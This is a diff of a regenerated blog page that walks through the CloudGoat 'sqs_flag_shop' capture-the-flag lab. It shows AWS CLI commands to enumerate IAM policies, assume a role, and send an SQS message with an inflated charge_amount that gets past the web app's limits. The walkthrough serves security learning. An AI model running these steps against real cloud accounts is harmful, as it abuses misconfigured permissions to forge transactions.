@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -486,7 +486,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Buy FLAG successfully on the shop site</p>
 <h3 id="solution">Solution</h3>
 <p>Start the scenario using the following command</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create sqs_flag_shop
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create sqs_flag_shop
 </span></span></code></pre></div>
 
 
@@ -508,12 +508,12 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <li>IAM Users x 1</li>
 </ul>
 <p>It takes a bit of time to spin it all up but once its done, you are provided with access key and secret key for an IAM user and a website url.
-<img src="image.png" alt="configure creds">
+<img src="/posts/cloud-security-6/image.png" alt="configure creds">
 Once we configure the profile, we can start enumerating the permissions of the given user.
-<img src="image-1.png" alt="enumerate policy">
+<img src="/posts/cloud-security-6/image-1.png" alt="enumerate policy">
 Our user has one inline policy - <code>cg-sqs-scenario-assumed-role</code>. Lets see what that policy gives access to.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-user-policy --user-name cg-sqs-user-cgid5aqajrysbi --policy-name cg-sqs-scenario-assumed-role --profile sqsuser
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-user-policy --user-name cg-sqs-user-cgid5aqajrysbi --policy-name cg-sqs-scenario-assumed-role --profile sqsuser
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;cg-sqs-user-cgid5aqajrysbi&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;cg-sqs-scenario-assumed-role&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyDocument&#34;</span>: {
@@ -536,15 +536,15 @@ Our user has one inline policy - <code>cg-sqs-scenario-assumed-role</code>. Lets
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>Apart from <code>iam:Get*</code> and <code>iam:List*</code>, we have another Action, <code>sts:AssumeRole</code> which allows us to assume the role <code>cg-sqs-send-message-cgid5aqajrysbi</code>. Lets see what that role would allow us to do.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cg-sqs-send-message-cgid5aqajrysbi --profile sqsuser
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws iam list-role-policies --role-name cg-sqs-send-message-cgid5aqajrysbi --profile sqsuser
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyNames&#34;</span>: [
 </span></span><span style="display:flex;"><span>        <span style="color:#e6db74">&#34;cg-sqs&#34;</span>
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// aws iam get-role-policy --role-name cg-sqs-send-message-cgid5aqajrysbi --policy-name cg-sqs --profile sqsuser
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;RoleName&#34;</span>: <span style="color:#e6db74">&#34;cg-sqs-send-message-cgid5aqajrysbi&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;cg-sqs&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;PolicyDocument&#34;</span>: {
@@ -563,14 +563,14 @@ Our user has one inline policy - <code>cg-sqs-scenario-assumed-role</code>. Lets
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>This allows us to <a href="https://docs.aws.amazon.com/AWSSimpleQueueService/latest/APIReference/API_SendMessage.html" target="_blank">SendMessage</a> and <a href="https://docs.aws.amazon.com/AWSSimpleQueueService/latest/APIReference/API_GetQueueUrl.html" target="_blank">GetQueueUrl</a> on the sqs queue <code>cash_charging_queue</code>.</p>
 <p>At this point, we can check out the given website to see what functionality that has to offer.
-<img src="image-2.png" alt="website interface">
+<img src="/posts/cloud-security-6/image-2.png" alt="website interface">
 We can see a shop interface with 3 items listed. The flag item costs <code>100,000,000</code> and it seems that we do not have enough balance to purchase it. We also have an option to &ldquo;charge cash&rdquo; which sends a post request to <code>/charge_cash/&lt;amount&gt;</code>.
-<img src="image-3.png" alt="charge cash">
+<img src="/posts/cloud-security-6/image-3.png" alt="charge cash">
 Trying to change the amount being charged in the post request results in error &ldquo;BAD REQUEST&rdquo;
-<img src="image-4.png" alt="curl attempt to change amt"></p>
+<img src="/posts/cloud-security-6/image-4.png" alt="curl attempt to change amt"></p>
 <p>The reason for this can be seen in the source code of the application which is revealed in the html source of the webpage.
-<img src="image-5.png" alt="html source"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#39;/charge_cash/&lt;cash&gt;&#39;</span>, methods<span style="color:#f92672">=</span>[<span style="color:#e6db74">&#39;POST&#39;</span>])
+<img src="/posts/cloud-security-6/image-5.png" alt="html source"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-py" data-lang="py"><span style="display:flex;"><span><span style="color:#a6e22e">@app.route</span>(<span style="color:#e6db74">&#39;/charge_cash/&lt;cash&gt;&#39;</span>, methods<span style="color:#f92672">=</span>[<span style="color:#e6db74">&#39;POST&#39;</span>])
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">charge_cash</span>(cash):
 </span></span><span style="display:flex;"><span>    cash <span style="color:#f92672">=</span> int(cash)
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> cash<span style="color:#f92672">==</span><span style="color:#ae81ff">1</span> <span style="color:#f92672">or</span> cash<span style="color:#f92672">==</span><span style="color:#ae81ff">5</span> <span style="color:#f92672">or</span> cash<span style="color:#f92672">==</span><span style="color:#ae81ff">10</span>:
@@ -586,31 +586,32 @@ Trying to change the amount being charged in the post request results in error &
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">return</span> <span style="color:#e6db74">&#34;BAD Request!!&#34;</span>
 </span></span></code></pre></div><p>This shows that we are only allowed to send cash=1,5 or 10 through the web server but since we can send sqs messages through AWS cli using the role we have access to, we can directly send the <code>message_body</code> to sqs queue url and there the limit of cash 10 is not applicable.</p>
 <p>To do that, first lets assume the role, <code>cg-sqs-send-message-cgid5aqajrysbi</code></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn arn:aws:iam::1234567890:role/cg-sqs-send-message-cgid5aqajrysbi --role-session-name sqssend --profile sqsuser
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn arn:aws:iam::1234567890:role/cg-sqs-send-message-cgid5aqajrysbi --role-session-name sqssend --profile sqsuser
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws configure --profile sqssend
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws configure set aws_session_token --profile sqssend &lt;session_token&gt;
 </span></span></code></pre></div><p>Now we can retreive the <a href="https://docs.aws.amazon.com/cli/latest/reference/sqs/get-queue-url.html" target="_blank">sqs queue url</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">//aws sqs get-queue-url --queue-name cash_charging_queue --profile sqssend --region us-east-1
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">//aws sqs get-queue-url --queue-name cash_charging_queue --profile sqssend --region us-east-1
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;QueueUrl&#34;</span>: <span style="color:#e6db74">&#34;https://queue.amazonaws.com/1234567890/cash_charging_queue&#34;</span>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>Next, send a message to the queue url we got using <a href="https://docs.aws.amazon.com/cli/latest/reference/sqs/send-message.html" target="_blank">send-message</a> with the payload:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{<span style="color:#f92672">&#34;charge_amount&#34;</span>:<span style="color:#ae81ff">100000000</span>}
-</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws sqs send-message --queue-url https://queue.amazonaws.com/1234567890/cash_charging_queue --message-body &#39;{&#34;charge_amount&#34;:100000000}&#39; --profile sqssend --region us-east-1
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span>{<span style="color:#f92672">&#34;charge_amount&#34;</span>:<span style="color:#ae81ff">100000000</span>}
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws sqs send-message --queue-url https://queue.amazonaws.com/1234567890/cash_charging_queue --message-body &#39;{&#34;charge_amount&#34;:100000000}&#39; --profile sqssend --region us-east-1
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;MD5OfMessageBody&#34;</span>: <span style="color:#e6db74">&#34;09e8057f2a35de68a6342a04b048c010&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;MessageId&#34;</span>: <span style="color:#e6db74">&#34;c8bcace3-3978-430a-91e5-428584803b99&#34;</span>
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>If we check back with the website now, we can see that our exploit is successful and we have enough balance to order the flag.
-<img src="image-6.png" alt="expl worked">
+<img src="/posts/cloud-security-6/image-6.png" alt="expl worked">
 Order the flag, then go to /receipt to get the flag.
-<img src="image-7.png" alt="got flag"></p>
+<img src="/posts/cloud-security-6/image-7.png" alt="got flag"></p>
 <blockquote>
-<p>Flag = FLAG{sqs-shop-super-secret-item}</p></blockquote>
+<p>Flag = FLAG{sqs-shop-super-secret-item}</p>
+</blockquote>
 <p>Stop the scenario.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy sqs_flag_shop
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy sqs_flag_shop
 </span></span></code></pre></div>
   
   
